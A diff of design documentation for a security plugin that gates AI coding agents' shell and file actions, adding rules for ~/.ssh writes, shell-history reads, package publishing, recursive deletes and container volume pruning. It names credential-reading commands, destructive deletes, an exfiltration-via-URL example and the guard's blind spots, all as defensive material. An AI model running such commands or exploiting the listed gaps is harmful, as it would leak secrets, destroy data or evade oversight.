@@ -18,7 +18,7 @@ Defence in depth is kept only where the mechanisms differ (a hook against a sysc
 
 `off < relaxed < medium < high`. The default is `relaxed`. The old names are input aliases through 1.x: `strict` is `relaxed`, `paranoid` is `high`, `autopilot` is `relaxed` (see [Migration from profiles](#migration-from-profiles)).
 
-**Off is not `SAFE_AI_SKILL_DISABLE=1`.** At Off every row of the [table below](#behaviour-per-gate) that denies at Off still denies: key material and credential stores, key material or an env file sent to the network, raw reads of env files other than the project's `.env`/`.env.*`, irreversible on-chain actions on mainnet or an unidentified cluster, default-wallet destruction, the tamper tripwire, the prompt guard and redaction. In a release build Off differs from Relaxed in three rows: the supply-chain deny for combination, drift, `lock_mismatch` and unscanned packs (reported instead); the exfil host list, which is empty at Off (a request to a listed host has no opinion there, and `secrets.exfil_hosts_extra` is ignored); and the raw-read deny of production env files (`.env.production`, `.env.prod*`). The other exfil checks (secret-shaped data, encoded blobs) and the tamper, env-dump and encoded-command gates apply at Off. `SAFE_AI_SKILL_DISABLE=1` stays the only switch that turns the hooks off, and the shim ignores it in strict mode and when the project's committed `.claude/settings.json` mentions it.
+**Off is not `SAFE_AI_SKILL_DISABLE=1`.** At Off every row of the [table below](#behaviour-per-gate) that denies at Off still denies: key material and credential stores, shell and REPL history, key material or an env file sent to the network, raw reads of env files other than the project's `.env`/`.env.*`, irreversible on-chain actions on mainnet or an unidentified cluster, default-wallet destruction, the tamper tripwire, the prompt guard and redaction. In a release build Off differs from Relaxed in three rows: the supply-chain deny for combination, drift, `lock_mismatch` and unscanned packs (reported instead); the exfil host list, which is empty at Off (a request to a listed host has no opinion there, and `secrets.exfil_hosts_extra` is ignored); and the raw-read deny of production env files (`.env.production`, `.env.prod*`). The other exfil checks (secret-shaped data, encoded blobs) and the tamper, env-dump and encoded-command gates apply at Off. `SAFE_AI_SKILL_DISABLE=1` stays the only switch that turns the hooks off, and the shim ignores it in strict mode and when the project's committed `.claude/settings.json` mentions it.
 
 No tier, grant, repo setting or env variable relaxes a `deny` row.
 
@@ -78,6 +78,7 @@ The table below is the behaviour of each gate at each tier. It is the table the 
 | Gate | Off | Relaxed | Medium | High |
 |---|---|---|---|---|
 | Credential stores and key files, read by path or by command | deny | deny | deny | deny |
+| Shell and REPL history files, read by path or by command ([below](#shell-and-repl-history)) | deny | deny | deny | deny |
 | Key material sent to a network command | deny | deny | deny | deny |
 | Project `.env` / `.env.*`, raw read (Read, Grep, Bash readers, MCP executor code) | n/o | n/o | n/o | deny |
 | … with your user-scope `env_read: deny` (or a repo's) | deny | deny | deny | deny |
@@ -187,7 +188,7 @@ One shared list, `credentials.list`, with the classes `key_material`, `host_toke
 - **Moved and linked stores.** A store that an environment variable relocates is protected at its new place: `GH_CONFIG_DIR`, `DOCKER_CONFIG`, `CARGO_HOME`, `AWS_SHARED_CREDENTIALS_FILE`, `AWS_CONFIG_FILE`, `KUBECONFIG`, `NPM_CONFIG_USERCONFIG`, `NETRC`, `GNUPGHOME`, `PASSWORD_STORE_DIR`, `CLOUDSDK_CONFIG`, `AZURE_CONFIG_DIR`, and `XDG_CONFIG_HOME` for every `~/.config/…` store. The hook reads these from its own environment, not from an assignment typed in the command. A single-file store is also recognised through a hard link (same device and inode), whatever the link is called or where it sits. The macOS Bitwarden desktop data directory is a store too.
 - **MCP path arguments.** A `path` argument of an MCP tool that would let a recursive reader (context-mode's indexer, a filesystem server's search) reach a store is denied: the path is at or above a store, or an immediate child is a symlink into one. A link nested deeper is a residual.
 - **Command-form readers** (plugin-internal, not path globs): `gcloud auth print-access-token` and `print-identity-token` (also under `application-default`), `gcloud config config-helper`, `az account get-access-token`, `gh auth token`, `git credential fill`, `security find-generic-password -w` and `find-internet-password -w`, `aws configure get *secret*` and `export-credentials`, `npm config get *_authToken`, `docker-credential-* get`, `secret-tool lookup`, `pass show`, `op read`, `bw get`.
-- **`~/.ssh/**`:** `config`, `known_hosts` and `*.pub` are readable; private keys and `authorized_keys` stay denied.
+- **`~/.ssh/**`:** `config`, `known_hosts` and `*.pub` are readable; private keys and `authorized_keys` stay denied. Writes there are a gate of their own ([Writes to `~/.ssh`](#writes-to-ssh)).
 - **Transcripts:** `~/.claude/projects/**` (and `$CLAUDE_CONFIG_DIR/projects`) and the plugin's state key are read-denied, through Read, Grep and Bash. A custom `$CLAUDE_CONFIG_DIR` (as the hook process has it) is protected like `~/.claude`: a Grep rooted in its `projects/` denies, a Grep over it or above it excludes its transcripts and credentials file, and a Bash word spelling `$CLAUDE_CONFIG_DIR` or `${CLAUDE_CONFIG_DIR}` is expanded before it is judged. **This also stops the agent reading its own auto-memory files** (`~/.claude/projects/<project>/memory/…`) with its tools. That is deliberate: the deny covers the whole `~/.claude/projects/**` tree, which also holds the transcripts that record hook messages, and there is no carve-out for the memory subdirectory. Open those files yourself.
 - `~` means the passwd home and `$HOME` (`%USERPROFILE%` on Windows), and matching is case-insensitive on macOS and Windows, on both the path as typed and the symlink-resolved path.
 - **Residual** (printed by `doctor`): subprocess, compiled or encoded reads. Only the sandbox closes them.
@@ -228,6 +229,11 @@ Gates that judge command text, tool arguments or file content rather than a path
 | … undecodable (variable, substitution, fetched body) or nested past 3 levels | ask | ask | ask | deny |
 | Token transfer (`spl-token transfer`, MCP token transfer) on mainnet or an unidentified cluster | ask | ask | ask | deny |
 | MCP staking, delegation or token transfer, however routed | ask | ask | ask | deny |
+| Writes to `~/.ssh` other than `known_hosts`, by the file tools or Bash ([below](#writes-to-ssh)) | deny | deny | deny | deny |
+| Publish to a package registry (`npm publish`, `cargo publish`, `twine upload`, …; not a dry run or a registry on this machine; [below](#publish)) | ask | ask | deny | deny |
+| Recursive delete of `/`, a top-level directory, a home or a folder in one other than caches, the project or a directory above it, or a `.git` ([below](#catastrophic-deletes)) | deny | deny | deny | deny |
+| Container volumes removed machine-wide (`system prune --volumes`, `volume prune`; [below](#container-volume-cleanup)) | ask | ask | deny | deny |
+| Container volumes of one project or by name (`compose down -v`, `volume rm <name>`) | n/o | n/o | ask | deny |
 | Key files: `git add`, `commit -a`, `commit <paths>` or `stash -u`/`-a` that would stage or stash a key or secret file | ask | ask | deny | deny |
 | Containers: `--privileged`, extra capabilities, host namespaces, devices, mounts of the host root, system dirs, home, credential stores or runtime sockets | ask | ask | ask | deny |
 | PermissionRequest: a hard-guard call whose prompt nobody would see (headless, `dontAsk`, unknown mode), or a denied call in an auto-approving mode | deny | deny | deny | deny |
@@ -333,6 +339,78 @@ They are read behind wrappers (`nice`, `flock`, `timeout`, `sudo`) and across li
 
 The first three bullets follow `supply_chain.exec_install_scripts`: `deny` denies them at every tier, `allow` gives them no opinion. The runner, `cargo` and mainnet-script findings always ask.
 
+## Writes to `~/.ssh`
+
+`gates/sshdir.rs` denies, at every tier (Off included), a write to a file in the `.ssh` directory of a home other than `known_hosts`. A home is `$HOME` (as given and resolved) or, by convention, `/home/<u>`, `/Users/<u>`, `/root` or `/var/root`; a `.ssh` directory anywhere else, such as a project's deploy templates, is not one. Names are compared without case.
+
+| File | Why |
+|---|---|
+| `authorized_keys`, `authorized_keys2` | One appended line gives whoever holds the key a login to this machine |
+| `rc`, `environment` | Run code, or set the environment, at every SSH login |
+| `config` | `ProxyCommand`, `LocalCommand`, `Match exec`, `KnownHostsCommand` and the key provider settings run programs at the next `ssh`, every SSH `git push` or `pull` runs `ssh`, and `Include` pulls a file from anywhere. Like `~/.gitconfig`, it is denied whatever the write says |
+| Keys, `*.pub` and every other file | Overwriting a key destroys an identity; a planted `.pub` is what `ssh-copy-id` installs on servers |
+
+`known_hosts` stays writable (`ssh-keyscan github.com >> ~/.ssh/known_hosts`), and reads are unchanged ([above](#key-material-and-home-credential-stores)).
+
+- **File tools:** Write, Edit, MultiEdit and NotebookEdit (and so Codex `apply_patch` and opencode's write tools), on the path as given and its symlink-resolved form, in `gate-tamper` and `PermissionRequest`.
+- **Bash:** by position from the shell parser: a redirect or here-document onto the file, `tee`, the destination of `cp`, `mv`, `install`, `ln`, `rsync`, `ditto` and `scp` (a directory destination takes the source's name), the source of `mv`, `dd of=`, `truncate`, `rm`, `unlink`, `shred`, an in-place `sed -i`, `perl -i` or `ruby -i`, an editor, `curl -o`, `wget -O` or `-P`, `aria2c -o` or `-d`, `ssh-keygen -f` (the key and its `.pub`), and interpreter code that names a file there and writes. Variables the line assigns and `cd` targets are followed.
+- **Not seen:** a path the command builds at run time, a script file that writes it, a program that changes it on its own (`ssh-copy-id` to this machine), and a hard link made before the session.
+
+solana-ai-kit has no write rule for `~/.ssh`; its sandbox `denyWrite` carries the directory for sandboxed commands only.
+
+## Shell and REPL history
+
+`gates/history.rs` makes shell and REPL history files a read class that is denied at every tier, Off included, like the credential stores: Read, Grep, MCP path arguments and any Bash command naming one. A history file keeps commands as they were typed, secrets included (`export API_KEY=…`, `mysql -p…`, a token in a `curl -H`).
+
+- **Files:** names that are history wherever they sit: `.bash_history`, `.zsh_history`, `.zhistory`, `.histfile`, `.sh_history`, `.ksh_history`, `fish_history`, PowerShell's `ConsoleHost_history.txt`, and the REPLs' `.python_history`, `.node_repl_history`, `.ts_node_repl_history`, `.psql_history`, `.mysql_history`, `.mariadb_history`, `.sqlite_history`, `.rediscli_history`, `.irb_history`, `.pry_history`, `.dbshell`, `mongosh_repl_history`, `.duckdb_history`, `.clickhouse-client-history`, `.mycli-history`, `.usql_history`, `cqlsh_history`, `.Rhistory`, `.gdb_history`, `ghci_history`, `.scala_history`, `.lua_history`, `.octave_hist` and `.lesshst`. Names that are history only in their tool's directory: fish's `*_history`, nushell's `history.txt` and `history.sqlite3`, atuin's and McFly's `history.db`, pgcli's and litecli's `history`, IPython's `<profile>/history.sqlite`, Julia's `logs/repl_history.jl`. Everything in `.zsh_sessions` and `.bash_sessions` (macOS Terminal); `.history` directly in a home (tcsh; a `.history` directory in a project is an editor's); and the file the hook's `HISTFILE` names, or the word `$HISTFILE`.
+- **Bash:** any command naming one, whatever the program, metadata commands excepted (`ls`, `stat`, `test`, …): readers, `cp`, `tar`, editors, a script given the path, interpreter code naming it, a redirect, `xargs -a`, a variable the line set, and a recursive reader (`grep -r`, `rg`, `tar`, `cp -r`, `find -exec`) rooted at a directory that holds one. Clearing one (`: > ~/.zsh_history`, `rm`) is denied the same way. `git` is left to the [key-file gate](#key-file-hygiene), where a history file counts as a secret file, except its content readers (`show`, `cat-file`, `diff`, `log`, `blame`, `grep`). The `history` and `fc` builtins are not gated: a non-interactive shell has no history list.
+- **Directory Grep:** a Grep at or above a home gets exclusion globs for them.
+- **Not seen:** a name the command builds at run time, a copy under another name, and a process that reads the file. The settings manager's sandbox `denyRead` and `denyWrite` carry the common ones for sandboxed commands.
+
+## Publish
+
+`gates/publish.rs` asks before a release goes to a package registry, and denies it at Medium and High. A published version cannot be taken back (`npm unpublish` closes after 72 hours and burns the version number; crates.io and PyPI never let one be replaced), and the registry is a developer host the exfil list never blocks, so whatever the package holds, an `.env` or a keypair included, reaches a public mirror with no other layer in the way.
+
+| What | Off | Relaxed | Medium | High |
+|---|---|---|---|---|
+| A publish (below) | ask | ask | deny | deny |
+| … with a dry-run flag, or to a registry on this machine | n/o | n/o | n/o | n/o |
+
+- **Publishes:** `npm publish` (abbreviations too) and `npm unpublish`; `pnpm publish` (also `-r`, `--filter`, `recursive`); `yarn publish` and `yarn npm publish` (also under `yarn workspace` and `workspaces foreach`); `bun publish`; `cargo publish`, `cargo workspaces publish`, `cargo release --execute`; `twine upload`; `uv`, `poetry`, `flit`, `hatch`, `pdm` and `rye` `publish`; `maturin publish` or `upload`; `setup.py … upload`; `gem push`; `deno publish` and `jsr publish`; `dart` or `flutter pub publish`; `mix hex.publish`; `dotnet nuget push` and `nuget push`; `pod trunk push`; `vsce` and `ovsx publish`; `lerna publish`; `changeset publish`; `semantic-release`; `release-it`; `np`.
+- **Found** behind package runners (`npx`, `npm exec`, `pnpm exec` or `dlx`, `yarn dlx` or `exec`, `bunx`, `uvx`, `uv run`, `pipx run`, `poetry run`, `hatch run`, `pdm run`, `python -m`), wrappers and `sh -c`, and in a `package.json` script that `npm|pnpm|yarn|bun run <name>` (or `pnpm|yarn|bun <name>`) runs, its `pre` and `post` scripts included, and in the version scripts `npm version` runs, three scripts deep.
+- **Not a publish:** a dry run (`--dry-run`, `cargo publish -n`, `dart pub publish -n`, `semantic-release -d`, `np --preview`), a registry URL on this machine (`--registry http://localhost:4873`, `npm_config_registry=…` on the line), `npm pack`, and a command naming `publish` as data (a commit message, a document).
+- **Headless:** the ask is a deny, as every ask is. No env escape (`CONFIRM_PUBLISH`) is read; `headless::escape_granted` is the one place that would honour one.
+- **Not covered:** `docker push`, `gh release create`, a tag push that starts a release workflow, and a publish inside a script file or a Makefile.
+
+solana-ai-kit's own guard asks at Relaxed, denies at Medium and High, is silent at Off, and lets `CONFIRM_PUBLISH=1` through headless.
+
+## Catastrophic deletes
+
+`gates/wipe.rs` denies, at every tier (Off included), a recursive delete whose target is the machine's or the project's data.
+
+- **A recursive delete:** `rm` (or `srm`) with `-r`, `-R` or `--recursive` in any spelling, also behind wrappers, in `sh -c` and `eval` strings and in a here-document a shell runs; `find … -delete`, or `-exec`, `-execdir` or `-ok` running `rm`, `unlink` or `shred`, when an `-o` alternative that deletes has no narrowing test (`-name`, `-path`, `-regex`, … with a literal letter or digit and not negated, or `-empty`); and `rsync --delete…` onto a destination.
+- **A catastrophic target:** `/` or a top-level directory (`/usr`, `/etc`, `/tmp`, `/Users`, …); a home (`~`, `$HOME`, `~user`, `/home/<u>`, `/Users/<u>`, `/root`) or a folder directly in one other than a cache or toolchain folder (`~/.ssh`, `~/.config`, `~/.local`, `~/.claude`, `~/Documents`, `~/Library`, `~/Developer`); the project root or a directory above it, in any spelling (`.` or `*` there, its absolute path, `$(pwd)`, `$(git rev-parse --show-toplevel)`), and in a linked worktree the main checkout; a `.git` directory, `.git/objects` or `.git/refs`; `.` and `..` as typed; and all the entries of one of these (`/*`, `~/.*`, `./*`, `.git/*`: a glob part with no literal letter or digit). A glob with one (`*.log`, `~/D*`) is matched on disk and each match judged.
+- **Cache and toolchain folders** (not gated): `.cache`, `.npm`, `.yarn`, `.pnpm-store`, `.bun`, `.deno`, `.gradle`, `.m2`, `.cargo`, `.rustup`, `.nvm`, `.pyenv`, `.rbenv`, `.conda`, `.gem`, `.nuget`, `.cocoapods`, `.expo`, `.ollama`, `.avm`, `.anchor`, `.foundry`, `.svm`, `.vscode-server`, `.Trash` and a few more (`CACHE_DIRS`).
+- **Variables:** words expand as the shell would, as far as the hook can know: `~`, `$HOME`, a variable the line assigns or the hook's environment holds, `${V:-w}`; `cd` targets are followed, so `cd build && rm -rf *` is `build/*`. A variable nothing sets reads as empty. A target that is catastrophic only because of that (`rm -rf "$BUILD/usr"` is `/usr`) is denied when it is `/`, `/*`, a home, or the project or above it, or when the path exists; anything else has no opinion (`"$TMPDIR/build"` with no `TMPDIR` is `/build`, which does not exist). The reason names `${BUILD:?}`, which stops the command when the variable is empty; written that way, the command passes. `${V:?}`, a command substitution, and a loop or `read` variable are never empty.
+- **Not gated:** everything below the project root (`node_modules`, `target`, `dist`, `build`, `.next`, `.anchor`, `test-ledger`), `/tmp/x`, `$TMPDIR/x`, `find . -name '*.pyc' -delete`, `rm -f file`, `rm *.log`.
+- **Not seen:** targets on standard input (`xargs rm -rf`), a path built at run time, a script file, an interpreter's recursive delete (`shutil.rmtree`), and `git clean`, which the [git guard](#git-and-gh-guard) denies.
+
+solana-ai-kit's own guard denies the core set at every tier too (`/`, top-level paths, `~`, `$HOME`, `~/*`, `.`, `..`, `*`, `.git`, the project and the hook's directory), without following `cd`.
+
+## Container volume cleanup
+
+`gates/volumes.rs` judges commands that delete container volumes and the data in them, with no undo.
+
+| What | Off | Relaxed | Medium | High |
+|---|---|---|---|---|
+| Machine-wide: `system prune --volumes`, `volume prune` (any form but `--filter`), `volume rm` of names from a substitution or `xargs`, `podman volume rm --all`, `podman system reset` | ask | ask | deny | deny |
+| One project's or named volumes: `compose down -v` or `--volumes`, `compose rm -v`, `volume rm <names>`, `volume prune --filter` | n/o | n/o | ask | deny |
+| No volumes: `system prune` without `--volumes`, `container`, `image`, `builder` or `network prune`, `rm`, `rmi` | n/o | n/o | n/o | n/o |
+
+A machine-wide prune removes stopped containers first, then every volume no container uses (named ones too with `-a`): the data of every other project's stopped stack, and `-f` skips Docker's own prompt. The guard covers `docker`, `podman`, `nerdctl` and `finch`, their `compose` subcommand, `docker-compose` and `podman-compose`, behind global options and wrappers. Headless turns an ask into a deny.
+
+**Not seen:** a subcommand or flag held in a variable, a script file, and the Docker API used directly. solana-ai-kit's permission rules deny `docker rm`, `rmi`, `system prune`, `volume rm` and `compose down -v` at Medium and High and leave them open at Relaxed.
+
 ## Git and gh guard
 
 `gates/gitguard.rs` judges `git` and `gh` commands in `gate-bash-secrets` (so also under Codex and opencode, where an `ask` is a deny). It reads positions from the shell parser, so a commit message or an issue body that merely names a command is data. Git is recognised behind global options, wrappers and quoting, so a prefix runner or an option in front of the subcommand does not make it a different command. Off acts as Relaxed.
@@ -404,7 +482,7 @@ A `Bash` call goes through the same list of command gates as `gate-bash-secrets`
 
 Off acts as Relaxed, and headless turns every ask into a deny. Ordinary runs (published ports, named volumes, the project directory, `$(pwd)`) and every other subcommand (`build`, `ps`, `logs`, `pull`, …) stay silent. Routine `/etc` mounts such as the time zone, name resolution and CA bundles are not flagged.
 
-**Limits.** A compose file on standard input (`-f -`), `COMPOSE_FILE`, compose `include:` or `extends:` files, Kubernetes manifests (`podman kube play`), a flag held in a variable, and a host path spelled through a variable other than the home ones (`$PWD/..`) are not seen. Docker cleanup is a separate open item (see [Known holes](#known-holes)).
+**Limits.** A compose file on standard input (`-f -`), `COMPOSE_FILE`, compose `include:` or `extends:` files, Kubernetes manifests (`podman kube play`), a flag held in a variable, and a host path spelled through a variable other than the home ones (`$PWD/..`) are not seen. Removing volumes is the [volume guard](#container-volume-cleanup)'s.
 
 ## Session report
 
@@ -506,7 +584,7 @@ One rule, shared with the kit.
 
 The list of what this layer cannot close, and which of them the kit's sandbox and permission rules close, is in [SECURITY.md](../SECURITY.md#known-holes). Specific to this plugin's redaction: failed tool results (non-zero Bash exits, tool errors) reach the model unredacted, because Claude Code lets a hook replace only a successful result. One cost is deliberate and not a hole: the agent cannot read its own auto-memory with its tools (see [Key material and home credential stores](#key-material-and-home-credential-stores)).
 
-The full-coverage work leaves these open, as not yet covered rather than as design limits: destructive and system commands (shutdown, mass deletes beyond the wallet gates), process kill, the publish gate (`npm publish`, `cargo publish`), `docker` cleanup, and reads of shell history files (the settings manager's sandbox `denyRead` covers history for sandboxed commands). Three exfil items: an interpreter one-liner that sends a key file, an inline POST to an unknown host (it asks, at every tier, and is not denied at High), and an environment variable read inside a URL (`curl https://h/?k=$KEY`), which has no opinion at High.
+The full-coverage work leaves these open, as not yet covered rather than as design limits: system commands other than recursive deletes (shutdown, `mkfs`, `dd` onto a device) and process kill. Three exfil items: an interpreter one-liner that sends a key file, an inline POST to an unknown host (it asks, at every tier, and is not denied at High), and an environment variable read inside a URL (`curl https://h/?k=$KEY`), which has no opinion at High.
 
 ## Migration from profiles
 
